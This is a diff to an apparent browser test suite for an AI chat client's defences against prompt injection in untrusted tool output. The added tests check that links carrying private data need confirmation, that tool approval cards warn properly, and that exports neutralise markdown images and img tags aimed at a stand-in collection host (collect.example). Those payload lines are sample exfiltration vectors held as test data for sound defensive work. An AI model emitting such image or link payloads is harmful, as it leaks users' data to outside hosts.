@@ -77,7 +77,13 @@ TEST = r"""
     check("control: no question in a clean chat", !click(answer().querySelector("a")) && asked.length === 0);
     check("an answer never loads a remote image", !answer().querySelector("img"));
     addNode(state.activeConv, { id: "n1", role: "tool", name: "web_fetch", content: EVIL, untrusted: src }, null);
-    check("after outside text the full address is asked", click(answer().querySelector("a")) && asked.length === 1 && asked[0].includes("?d=private"), JSON.stringify(asked));
+    opened.length = 0;
+    const held = answer().querySelector("a");
+    check("after outside text a link has no address for the browser", !held.hasAttribute("href") && held.title.includes("?d=private"), held.outerHTML);
+    check("the full address is asked", click(held) && asked.length === 1 && asked[0].includes("?d=private") && opened.length === 0, JSON.stringify(asked));
+    window.confirm = () => true;
+    held.click();
+    check("and opened after a yes", opened.length === 1 && opened[0][0].includes("?d=private") && /noreferrer/.test(opened[0][2]), JSON.stringify(opened));
 
     // the review of an MCP server
     const rv = { name: EVIL, review: { approval_id: "mcp_1", kind: "changed", program: EVIL, args: [EVIL], files: [{ path: EVIL, sha256: "0" }, null], access: EVIL, names: [EVIL],
@@ -95,13 +101,21 @@ TEST = r"""
     const p = askApproval({ approval_id: "a", risk: "read", summary: EVIL, can_always: false, tier: "strict", expires_in: 300, warnings: [EVIL],
                             untrusted: { sources: src, passages: [{ text: EVIL, why: "w", source: "s" }] } }, { function: { name: "fs_read", arguments: EVIL } }, ctl.signal, "");
     inert("approval card", $("apr-modal"));
+    check("the full arguments are closed when the summary is whole", !$("apr-full").open && $("apr-cut").hidden);
     check("strict part shown, no always, the yes is not the main button", !$("apr-ut").hidden && getComputedStyle($("apr-always")).display === "none" && getComputedStyle($("apr-ut")).display !== "none" && $("apr-once").className !== "primary" && document.activeElement !== $("apr-once"));
     ctl.abort();
     await p;
     const p2 = askApproval({ approval_id: "a", risk: "network", summary: "s", can_always: true, tier: "normal", untrusted: null }, { function: { name: "web_fetch", arguments: "{}" } }, new AbortController().signal, "");
+    state.aprResolve("deny");
+    await p2;
+    const p3 = askApproval({ approval_id: "a", risk: "mcp", summary: "cut", summary_hidden: 5000, can_always: false, tier: "normal", untrusted: null }, { function: { name: "x", arguments: "{}" } }, new AbortController().signal, "");
+    check("a cut summary opens the full arguments", $("apr-full").open && !$("apr-cut").hidden && /5.?000/.test($("apr-cut").textContent), $("apr-cut").textContent);
+    state.aprResolve("deny");
+    await p3;
+    const p4 = askApproval({ approval_id: "a", risk: "network", summary: "s", can_always: true, tier: "normal", untrusted: null }, { function: { name: "web_fetch", arguments: "{}" } }, new AbortController().signal, "");
     check("control: the normal card", getComputedStyle($("apr-ut")).display === "none" && getComputedStyle($("apr-always")).display !== "none" && $("apr-once").className === "primary");
     state.aprResolve("deny");
-    check("the answer comes back", (await p2) === "deny");
+    check("the answer comes back", (await p4) === "deny");
 
     // forks, compact copies, exports, imports
     check("every branch counts", untrustedSources(state.activeConv).length >= 2);
@@ -114,6 +128,12 @@ TEST = r"""
     check("HTML export: inert", !doc.querySelector("script,img,iframe,a,svg,h2") && doc.body.textContent.includes(EVIL.slice(0, 200)), saved.slice(-900));
     exportActive("md");
     check("Markdown export: a code block that the text cannot close", saved.includes("````text\n" + EVIL + "\n````"), saved);
+    addNode(state.activeConv, { id: "n2", role: "assistant", content: "a ![x](https://collect.example/?d=1) <img src=https://collect.example/2> 1 < 2", reasoning: "![y][r]" }, "n1");
+    state.activeConv.messages = state.activeConv.nodes.slice();
+    exportActive("md");
+    check("Markdown export: no live image or tag in an answer", saved.includes("a !\\[x](https://collect.example/?d=1) &lt;img src=https://collect.example/2> 1 < 2") && saved.includes("!\\[y][r]"), saved.slice(-500));
+    await exportHtml();
+    check("HTML export: links keep their address", !saved.includes("data-href") && !new DOMParser().parseFromString(saved, "text/html").querySelector("img"), saved.slice(-500));
     const imp = normalizeImport([{ role: "user", content: "hi" }, { role: "assistant", content: "a" }], "chat.json");
     check("an imported chat is outside text", untrustedSources(imp).some(u => u.kind === "import" && u.source === "chat.json"), JSON.stringify(imp).slice(0, 300));
     await new Promise(r => setTimeout(r, 300));
